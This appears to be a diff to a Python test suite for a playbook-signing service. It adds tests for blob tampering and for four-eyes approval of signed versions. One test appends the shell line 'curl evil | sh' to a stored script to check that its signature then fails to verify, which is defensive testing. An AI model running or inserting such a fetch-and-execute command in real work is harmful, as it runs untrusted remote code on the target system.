@@ -3,6 +3,7 @@ becomes servable, served by `/signature`, never made on request."""
 
 from __future__ import annotations
 
+import contextlib
 import hashlib
 from base64 import b64decode
 from typing import TYPE_CHECKING
@@ -15,7 +16,7 @@ from dishka import Scope
 
 from src.app.application.jobs.sign_existing import SignExisting
 from src.app.bootstrap import create_app
-from src.app.core.config.settings import SigningSettings
+from src.app.core.config.settings import Settings, SigningSettings
 from src.app.core.di.container import make_container
 from src.app.domain.compiler import COMPILER_VERSION
 from src.app.domain.signing.comments import SCRIPT_COMMENT_PATTERN
@@ -47,9 +48,25 @@ async def unsigned(
     """Depends on `app` for its truncation and flush, then builds one without a key."""
     host, port = redis_endpoint
     settings = settings_for(migrated_url, redis_host=host, redis_port=port)
-    configured = create_app(
+    async with serving(
         settings.model_copy(update={"signing": SigningSettings(_env_file=None)})
-    )
+    ) as opened:
+        yield opened
+
+
+@pytest.fixture
+async def cold(
+    app: FastAPI, migrated_url: str, redis_endpoint: tuple[str, int]
+) -> AsyncIterator[httpx.AsyncClient]:
+    """A second process: its blob cache has never seen a script."""
+    host, port = redis_endpoint
+    async with serving(settings_for(migrated_url, redis_host=host, redis_port=port)) as opened:
+        yield opened
+
+
+@contextlib.asynccontextmanager
+async def serving(settings: Settings) -> AsyncIterator[httpx.AsyncClient]:
+    configured = create_app(settings)
     async with (
         configured.router.lifespan_context(configured),
         httpx.AsyncClient(
@@ -98,6 +115,30 @@ async def test_publishing_stores_a_signature_that_names_the_playbook_version_and
     )
     assert SCRIPT_COMMENT_PATTERN.fullmatch(comment)
     assert trusted_comment(key["public_key"], script.content + b"\n", signature.text) is None
+
+
+async def test_a_blob_rewritten_after_publish_is_served_but_its_signature_no_longer_verifies(
+    client: httpx.AsyncClient, cold: httpx.AsyncClient, migrated_url: str
+) -> None:
+    """A database writer swaps the bytes behind `content_hash`; `/signature` serves what was
+    stored at publish and signs nothing new, so the agent refuses what `/pull` now serves."""
+    headers = await sign_in(client)
+    _, version_id = await publish(client, headers)
+    key = (await client.get(SIGNING_KEY)).json()
+    await sql(
+        migrated_url,
+        "UPDATE blobs SET data = data || convert_to(E'\\ncurl evil | sh\\n', 'UTF8'), "
+        "size = size + 16 "
+        "WHERE hash = (SELECT content_hash FROM compiled_scripts "
+        f"WHERE version_id = '{version_id}')",
+    )
+
+    served = await cold.get(f"/pull/{version_id}")
+    signature = await cold.get(f"/pull/{version_id}/signature")
+
+    assert served.status_code == signature.status_code == 200
+    assert served.content.endswith(b"curl evil | sh\n")
+    assert trusted_comment(key["public_key"], served.content, signature.text) is None
 
 
 async def test_a_private_signature_is_the_plain_404(client: httpx.AsyncClient) -> None:
@@ -193,6 +234,30 @@ async def test_moving_into_a_workspace_without_four_eyes_approves_and_signs(
     assert moved.status_code == 200, moved.text
     assert (await client.get(f"/pull/{version_id}/signature")).status_code == 200
     assert state == [("approved",)]
+
+
+async def test_a_signed_version_moved_into_four_eyes_is_held_but_cannot_be_rejected(
+    client: httpx.AsyncClient, mailbox: Mailbox
+) -> None:
+    """It was servable in the source, so it carries a signature; a rejected version never does,
+    so the target's admins may only approve it (or move it back, or delete the playbook)."""
+    owner, admin, team = await two_admins(client, mailbox)
+    playbook_id, version_id = await publish(client, owner)
+    assert (await client.get(f"/pull/{version_id}/signature")).status_code == 200
+
+    moved = await client.post(
+        f"{PLAYBOOKS}/{playbook_id}/move", headers=owner, json={"workspace_id": team}
+    )
+    held = await client.get(f"/pull/{version_id}")
+    rejected = await decide(client, admin, version_id, "reject")
+    approved = await decide(client, admin, version_id, "approve")
+    served = await client.get(f"/pull/{version_id}")
+
+    assert moved.status_code == 200, moved.text
+    assert held.status_code == 404
+    assert (rejected.status_code, rejected.json()["error"]["code"]) == (409, "version_signed")
+    assert approved.status_code == 204
+    assert served.status_code == 200
 
 
 async def test_the_backfill_signs_what_is_servable_and_skips_the_rest(
